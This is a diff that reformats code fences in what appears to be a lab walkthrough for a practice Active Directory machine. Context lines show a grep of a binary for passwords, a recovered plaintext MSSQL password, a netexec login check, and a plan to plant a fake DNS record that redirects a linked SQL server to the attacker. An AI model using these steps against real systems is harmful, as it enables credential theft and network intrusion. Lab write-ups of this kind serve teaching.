@@ -33,7 +33,7 @@ The case combines directory identity with credentials exposed in service artifac
 
 ## Attack Chain Overview
 
-```
+```text
 SMB Share (software$)
     ↓
 Connection String in Binary (strings + grep)
@@ -126,7 +126,7 @@ strings -e l overwatch.exe | grep -iE "password|user|sql|connection"
 ```
 
 **🎯 FOUND — Hardcoded MSSQL connection string:**
-```
+```text
 Server=localhost;Database=SecurityLogs;User Id=sqlsvc;Password=TI0LKcfHzZw1Vv;
 ```
 
@@ -137,7 +137,7 @@ Server=localhost;Database=SecurityLogs;User Id=sqlsvc;Password=TI0LKcfHzZw1Vv;
 # Why here: confirm the hardcoded password found in the binary is valid for remote database access.
 netexec mssql TARGET_IP -u sqlsvc -p 'TI0LKcfHzZw1Vv' --port 6520
 ```
-```
+```text
 [+] overwatch.htb\sqlsvc:TI0LKcfHzZw1Vv
 ```
 **✅ Valid credentials confirmed.**
@@ -337,7 +337,7 @@ EXEC ('SELECT @@version') AT SQL07;
 Since `sqlsvc` is a service account with **DNS modification rights** in Active Directory, we can create a fake A record.
 
 **Attack Flow:**
-```
+```text
 sqlsvc creates DNS record: SQL07.overwatch.htb → [Attacker IP]
     ↓
 SQL Server queries linked server SQL07
@@ -472,7 +472,7 @@ Get-ChildItem -Path "HKLM:\SYSTEM\CurrentControlSet\Services" |
 ```
 
 **Result:** Custom service **`overwatch`** found:
-```
+```text
 Service: overwatch
 ImagePath: C:\Program Files\nssm-2.24\win64\nssm.exe
 ```
